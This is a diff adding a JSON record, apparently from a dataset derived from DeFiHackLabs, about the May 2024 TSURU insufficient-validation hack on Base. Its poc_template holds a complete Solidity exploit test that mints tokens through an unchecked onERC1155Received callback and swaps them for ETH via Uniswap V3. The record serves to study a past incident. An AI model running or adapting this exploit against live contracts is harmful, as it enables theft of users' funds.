@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240510_tsuru",
+  "slug": "tsuru_insufficientval",
+  "vuln_type": "Insufficient Validation",
+  "protocol_name": "TSURU",
+  "attack_date": "2024-05-10",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "TSURU - Insufficient Validation - Lost: 140K - Lost: 140K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"./../interface.sol\";\n\nimport \"../basetest.sol\";\n// @KeyInfo - Total Lost : 140K\n// Attacker :https://basescan.org/address/0x7A5Eb99C993f4C075c222F9327AbC7426cFaE386\n// Attack Contract :https://basescan.org/address/0xa2209b48506c4e7f3a879ec1c1c2c4ee16c2c017\n// Vulnerable Contract :https://basescan.org/address/0x75Ac62EA5D058A7F88f0C3a5F8f73195277c93dA\n// Attack Tx :https://basescan.org/tx/0xe63a8df8759f41937432cd34c590d85af61b3343cf438796c6ed2c8f5b906f62\n\n// @Info\n// Vulnerable Contract Code :https://basescan.org/address/0x75Ac62EA5D058A7F88f0C3a5F8f73195277c93dA#code\n\n// @Analysis\n// Post-mortem : https://base.tsuru.wtf/usdtsuru-exploit-incident-report\n// Twitter Guy : https://x.com/shoucccc/status/1788941548929110416\n// Hacking God : https://x.com/SlowMist_Team/status/1788936928634834958\n\npragma solidity ^0.8.0;\n\ninterface IWrapper is IERC20 {\n    function onERC1155Received(address, address from, uint256 id, uint256 amount, bytes calldata) external;\n}\n\n// Uniswap V3 Pool Interface\ninterface IUniswapV3Pool {\n    function swap(\n        address recipient,\n        bool zeroForOne,\n        int256 amountSpecified,\n        uint160 sqrtPriceLimitX96,\n        bytes calldata data\n    ) external returns (int256 amount0, int256 amount1);\n\n    function token0() external view returns (address);\n    function token1() external view returns (address);\n}\n\ncontract TsuruExploit is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 14_279_784;\n\n    //Uniswapv3 constants\n    uint160 internal constant MIN_SQRT_RATIO = 4_295_128_739;\n    uint160 internal constant MAX_SQRT_RATIO = 1_461_446_703_485_210_103_287_273_052_203_988_822_378_723_970_342;\n    address UNISWAP_V3_POOL = 0x913b1658dd001dFF93D3AF2A657523F1eed53917;\n\n    //The vulernable contract\n    address tsuruwrapper = 0x75Ac62EA5D058A7F88f0C3a5F8f73195277c93dA;\n    address weth = 0x4200000000000000000000000000000000000006;\n\n    //Expected profits\n    uint256 expectedTokens = 167_200_000 ether;\n    uint256 expectedETH = 137.904209005799603676 ether;\n\n    IWrapper wrapper = IWrapper(tsuruwrapper);\n\n    function setUp() public {\n        vm.createSelectFork(\"base\", blocknumToForkFrom);\n        fundingToken = weth;\n    }\n\n    function testExploit() public balanceLog {\n        //First mint tokens with vulerable on onERC1155Received function\n        wrapper.onERC1155Received(address(0), address(this), 0, 418, new bytes(0));\n        assertEq(wrapper.balanceOf(address(this)), expectedTokens, \"Not enough tokens\");\n\n        //Swap the tokens to ETH via UniV3 pool\n        _v3Swap(tsuruwrapper, weth, expectedTokens, address(this));\n        assertEq(getFundingBal(), expectedETH, \"Not enough ETH\");\n    }\n\n    function _v3Swap(address tokenIn, address tokenOut, uint256 amount, address destTo) internal {\n        if (amount == 0) {\n            return;\n        }\n        bool zeroForOne = tokenIn < tokenOut;\n        uint160 sqrt = zeroForOne ? MIN_SQRT_RATIO + 1 : MAX_SQRT_RATIO - 1;\n        IUniswapV3Pool(UNISWAP_V3_POOL).swap(\n            destTo, zeroForOne, int256(amount), sqrt, zeroForOne ? bytes(\"1\") : bytes(\"\")\n        );\n    }\n\n    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata data) external {\n        require(msg.sender == address(UNISWAP_V3_POOL), \"Invalid caller\");\n        bool zeroForOne = data.length > 0;\n        address tokenOut = zeroForOne\n            ? IUniswapV3Pool(UNISWAP_V3_POOL).token0()\n            : IUniswapV3Pool(UNISWAP_V3_POOL).token0() == weth ? tsuruwrapper : weth;\n\n        uint256 amountOut = uint256(zeroForOne ? amount0Delta : amount1Delta);\n\n        IERC20(tokenOut).transfer(msg.sender, amountOut);\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-05/TSURU_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "140K"
+  }
+}
